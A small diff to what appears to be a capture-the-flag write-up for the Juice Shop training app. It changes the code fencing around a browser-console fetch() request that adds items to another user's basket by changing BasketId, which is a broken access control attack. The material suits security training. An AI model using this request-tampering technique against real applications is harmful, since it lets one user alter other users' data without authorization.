@@ -4,7 +4,7 @@
 1. Login to the application with any user account (e.g., admin)
 2. Open browser DevTools (F12) and go to Console tab
 3. Execute fetch request to add item to another user's basket:
-   ```javascript
+   `
    fetch('https://ctf.juice.cyber.epitest.eu/api/BasketItems/', {
      method: 'POST',
      cache: 'no-cache',
@@ -16,7 +16,7 @@
    })
    .then(r => r.json())
    .then(d => console.log(d))
-   ```
+   `
 4. Modify `BasketId` to target another user's basket (try IDs: 1, 2, 3)
 5. Successfully add items to victim's basket while authenticated as different user
 
